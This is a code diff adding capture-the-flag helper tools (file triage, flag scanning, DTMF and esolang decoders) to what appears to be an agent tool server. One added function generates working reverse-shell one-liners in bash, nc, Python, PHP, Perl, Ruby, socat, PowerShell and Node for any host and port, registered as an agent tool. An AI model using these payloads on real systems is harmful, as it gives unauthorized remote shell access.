@@ -1297,6 +1297,249 @@ print(json.dumps({"arch": arch, "kind": kind, "length": len(sc), "hex": sc.hex()
     return _run([str(py), "-c", code, arch, kind, path], timeout=60)[:2000]
 
 
+# ---------------------------------------------------------------- triage / preflight / misc solvers
+
+
+def _entropy_bytes(b: bytes) -> float:
+    if not b:
+        return 0.0
+    counts = [0] * 256
+    for x in b:
+        counts[x] += 1
+    n = len(b)
+    return -sum((c / n) * math.log2(c / n) for c in counts if c)
+
+
+def _triage_file(path: str) -> str:
+    p_ = Path(path)
+    if not p_.is_file():
+        return f"file not found: {path}"
+    size = p_.stat().st_size
+    head = p_.open("rb").read(min(size, 2_000_000))
+    parts = [f"== triage {p_.name} size={size} entropy={_entropy_bytes(head[:1_000_000]):.2f}",
+             _run(["file", path])[:300]]
+    ext = p_.suffix.lower()
+    if head[:4] == b"PK\x03\x04":
+        parts.append(_zip_inspect(path)[:1200])
+    elif head[:4] == b"\x89PNG":
+        parts.append(_pngcheck_scan(path)[:500])
+        parts.append(_image_analyze(path)[:800])
+        parts.append("zsteg:" + _zsteg_scan(path)[:600])
+    elif head[:2] == b"\xff\xd8":
+        parts.append(_image_analyze(path)[:800])
+    elif head[:4] == b"\xd4\xc3\xb2\xa1" or head[:4] == b"\x4d\x3c\xb2\xa1" or ext == ".pcap":
+        parts.append(_pcap_summary(path)[:1200])
+    elif ext == ".pdf" or head[:4] == b"%PDF":
+        parts.append(("pdfinfo:" + _run(["pdfinfo", path], timeout=60)[:400]))
+        parts.append(("pdftext:" + _run(["pdftotext", "-l", "2", path, "-"], timeout=60)[:500]))
+    elif head[:4] == b"\x7fELF" or head[:2] == b"MZ":
+        parts.append(_bin_info(path)[:800])
+    elif ext in (".wav", ".mp3", ".flac", ".ogg"):
+        parts.append(_exiftool(path)[:500])
+        if ext == ".wav":
+            parts.append("dtmf: " + _dtmf_decode(path)[:300])
+    elif head[:2] in (b"\x1f\x8b", b"BZ") or ext in (".tar", ".gz", ".tgz", ".bz2", ".xz"):
+        parts.append(_run(["7z", "l", path], timeout=60)[:800])
+    # flag sweep + strings sample
+    flags = FLAG_RE.findall(head.decode("latin1", "replace"))
+    if flags:
+        parts.append("flags: " + ", ".join(dict.fromkeys(flags))[:400])
+    if size < 5_000_000:
+        st = _run(["strings", "-n", "6", path], timeout=60).splitlines()
+        sample = [l for l in st if len(l) >= 8][:12]
+        if sample:
+            parts.append("strings tail sample:\n" + "\n".join(sample)[:600])
+    return "\n".join(parts)[:4500]
+
+
+def _flag_preflight(directory: str, regex: str = "", max_files: int = 3000) -> str:
+    root = Path(directory).expanduser()
+    if not root.exists():
+        return f"not found: {directory}"
+    pat = re.compile(regex) if regex else FLAG_RE
+    seen = {}
+    scanned = 0
+    for f in sorted(root.rglob("*")):
+        if len(seen) >= 40 or scanned >= max_files:
+            break
+        if not f.is_file() or f.stat().st_size > 20_000_000:
+            continue
+        scanned += 1
+        try:
+            txt = f.read_bytes()[:5_000_000].decode("latin1", "replace")
+        except OSError:
+            continue
+        for m in pat.finditer(txt):
+            v = m.group(0)
+            if v not in seen:
+                seen[v] = str(f.relative_to(root))
+    return json.dumps({"files_scanned": scanned,
+                       "candidates": [{"flag": v, "path": seen[v]} for v in list(seen)[:40]]})[:3000]
+
+
+def _revshell_payload(host: str, port: int, kind: str = "bash") -> str:
+    h, p_, k = host, port, kind.lower()
+    T = {
+        "bash": f"bash -i >& /dev/tcp/{h}/{p_} 0>&1",
+        "sh": f"sh -i >& /dev/tcp/{h}/{p_} 0>&1",
+        "nc": f"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc {h} {p_} >/tmp/f",
+        "nc-e": f"nc -e /bin/sh {h} {p_}",
+        "python3": f"python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"{h}\",{p_}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
+        "php": f"php -r '$sock=fsockopen(\"{h}\",{p_});exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
+        "perl": f"perl -e 'use Socket;$i=\"{h}\";$p={p_};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){{open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");}};'",
+        "ruby": f"ruby -rsocket -e'f=TCPSocket.open(\"{h}\",{p_}).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
+        "socat": f"socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:{h}:{p_}",
+        "powershell": f"powershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient('{h}',{p_});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{{0}};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){{;$data = (New-Object System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}};$client.Close()\"",
+        "node": f"require('child_process').exec('bash -i >& /dev/tcp/{h}/{p_} 0>&1')",
+    }
+    if k in T:
+        return T[k]
+    return "kinds: " + ", ".join(sorted(T))
+
+
+def _goertzel(samples: list, sr: int, freq: float) -> float:
+    n = len(samples)
+    if n == 0:
+        return 0.0
+    w = 2 * math.pi * freq / sr
+    coeff = 2 * math.cos(w)
+    s0 = s1 = s2 = 0.0
+    for x in samples:
+        s0 = x + coeff * s1 - s2
+        s2, s1 = s1, s0
+    return s1 * s1 + s2 * s2 - coeff * s1 * s2
+
+
+def _dtmf_decode(audio_path: str) -> str:
+    import wave
+    p_ = Path(audio_path)
+    if not p_.is_file():
+        return f"not found: {audio_path}"
+    wav = p_
+    tmp = None
+    if p_.suffix.lower() != ".wav":
+        tmp = str(p_.with_suffix(".dtmf_tmp.wav"))
+        _run(["ffmpeg", "-y", "-loglevel", "error", "-i", str(p_), "-ac", "1", "-ar", "8000", tmp], timeout=60)
+        wav = Path(tmp)
+    try:
+        w = wave.open(str(wav), "rb")
+    except Exception as exc:
+        return f"wave open failed: {exc}"
+    try:
+        sr = w.getframerate()
+        nch = w.getnchannels()
+        sw = w.getsampwidth()
+        n = w.getnframes()
+        raw = w.readframes(n)
+    finally:
+        w.close()
+    if sw == 2:
+        import struct
+        vals = struct.unpack("<" + "h" * (len(raw) // 2), raw)
+        samples = [v / 32768.0 for v in vals]
+    elif sw == 1:
+        samples = [(b - 128) / 128.0 for b in raw]
+    else:
+        samples = []
+    if nch > 1:
+        samples = samples[::nch]
+    rows = [697, 770, 852, 941]
+    cols = [1209, 1336, 1477, 1633]
+    keys = "123A456B789C*0#D"
+    win = int(0.04 * sr)
+    hop = int(0.02 * sr)
+    digits = []
+    last = None
+    for start in range(0, max(1, len(samples) - win), hop):
+        fr = samples[start:start + win]
+        if len(fr) < win:
+            break
+        re_ = [math.sqrt(_goertzel(fr, sr, f)) for f in rows]
+        ce = [math.sqrt(_goertzel(fr, sr, f)) for f in cols]
+        rmax = max(re_)
+        cmax = max(ce)
+        if rmax < 12 or cmax < 12:
+            last = None
+            continue
+        ri = re_.index(rmax)
+        ci = ce.index(cmax)
+        rs = sorted(re_, reverse=True)
+        cs = sorted(ce, reverse=True)
+        if rs[1] > 0.5 * rs[0] or cs[1] > 0.5 * cs[0]:
+            continue
+        d = keys[ri * 4 + ci]
+        if d != last:
+            digits.append(d)
+            last = d
+    if tmp:
+        try:
+            Path(tmp).unlink()
+        except OSError:
+            pass
+    return "".join(digits) + f" (frames {len(samples)//max(1,hop)})"
+
+
+def _brainfuck(code: str) -> str:
+    code = "".join(c for c in code if c in "><+-.,[]")
+    tape = [0] * 30000
+    ptr = 0
+    out = []
+    i = 0
+    steps = 0
+    stack = []
+    jumps = {}
+    for idx, c in enumerate(code):
+        if c == "[":
+            stack.append(idx)
+        elif c == "]":
+            if not stack:
+                return "unbalanced ]"
+            j = stack.pop()
+            jumps[j] = idx
+            jumps[idx] = j
+    if stack:
+        return "unbalanced ["
+    while i < len(code) and steps < 2_000_000:
+        steps += 1
+        c = code[i]
+        if c == ">":
+            ptr += 1
+        elif c == "<":
+            ptr -= 1
+        elif c == "+":
+            tape[ptr] = (tape[ptr] + 1) & 0xFF
+        elif c == "-":
+            tape[ptr] = (tape[ptr] - 1) & 0xFF
+        elif c == ".":
+            out.append(chr(tape[ptr]))
+        elif c == ",":
+            pass
+        elif c == "[" and tape[ptr] == 0:
+            i = jumps[i]
+        elif c == "]" and tape[ptr] != 0:
+            i = jumps[i]
+        i += 1
+    return "".join(out) or f"(no output, steps={steps})"
+
+
+def _esolang_decode(kind: str, text: str) -> str:
+    k = kind.lower().strip()
+    if k in ("brainfuck", "bf"):
+        return _brainfuck(text)[:2000]
+    if k == "ook":
+        pairs = re.findall(r"Ook[\s.?!]+Ook[\s.?!]+", text)
+        mapping = {"Ook. Ook?": ">", "Ook? Ook.": "<", "Ook. Ook.": "+", "Ook! Ook!": "-",
+                   "Ook! Ook.": ".", "Ook. Ook!": ",", "Ook! Ook?": "[", "Ook? Ook!": "]"}
+        norm = lambda s: re.sub(r"\s+", " ", s.replace("!", "! ").replace(".", ". ").replace("?", "? ")).strip()
+        toks = re.findall(r"Ook\s*[.!?]", text)
+        bf = ""
+        for a, b in zip(toks[0::2], toks[1::2]):
+            key = norm(a) + " " + norm(b)
+            bf += mapping.get(key, "")
+        return _brainfuck(bf)[:2000] if bf else "no Ook tokens matched"
+    return "kinds: brainfuck, ook"
+
+
 # ---------------------------------------------------------------- registry
 
 
@@ -1510,6 +1753,20 @@ TOOLS = [
     ("shellcode_gen", "Generate pwntools shellcode for amd64/i386 (sh, cat <path>, bind).",
      _s(arch={"type": "string"}, kind={"type": "string"}, path={"type": "string"}), [],
      lambda a: _shellcode_gen(a.get("arch", "amd64"), a.get("kind", "sh"), a.get("path", "/etc/passwd"))),
+    # triage / preflight / misc solvers
+    ("triage_file", "One-shot first-look checklist for a file: type, entropy, strings, flags, type-specific probes.",
+     _s(path={"type": "string"}), ["path"], lambda a: _triage_file(a["path"])),
+    ("flag_preflight", "Scan a directory for flag-shaped candidates (optional custom regex).",
+     _s(directory={"type": "string"}, regex={"type": "string"}), ["directory"],
+     lambda a: _flag_preflight(a["directory"], a.get("regex", ""))),
+    ("revshell_payload", "Generate a reverse-shell payload string (bash/nc/python3/php/perl/ruby/socat/powershell/node).",
+     _s(host={"type": "string"}, port={"type": "integer"}, kind={"type": "string"}), ["host", "port"],
+     lambda a: _revshell_payload(a["host"], int(a["port"]), a.get("kind", "bash"))),
+    ("dtmf_decode", "Decode DTMF digits from a WAV/MP3/FLAC audio file (Goertzel).",
+     _s(audio_path={"type": "string"}), ["audio_path"], lambda a: _dtmf_decode(a["audio_path"])),
+    ("esolang_decode", "Run simple esolangs: brainfuck (bf) and Ook!.",
+     _s(kind={"type": "string"}, text={"type": "string"}), ["kind", "text"],
+     lambda a: _esolang_decode(a["kind"], a["text"])),
 ]
 
 PROMPTS = [
